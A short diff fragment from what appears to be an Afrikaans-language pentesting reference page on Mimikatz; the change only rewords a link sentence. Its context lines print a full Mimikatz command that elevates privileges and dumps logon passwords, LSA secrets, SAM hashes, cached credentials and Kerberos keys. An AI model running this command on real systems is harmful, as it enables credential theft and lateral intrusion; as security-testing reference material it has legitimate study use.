@@ -18,7 +18,7 @@ lsadump::sam
 mimikatz "privilege::debug" "token::elevate" "sekurlsa::logonpasswords" "lsadump::lsa /inject" "lsadump::sam" "lsadump::cache" "sekurlsa::ekeys" "exit"
 ```
 
-**Vind uit wat Mimikatz nog kan doen op** [**hierdie bladsy**](credentials-mimikatz.md).
+**Vind ander dinge wat Mimikatz kan doen op** [**hierdie bladsy**](credentials-mimikatz.md).
 
 ### Invoke-Mimikatz
 
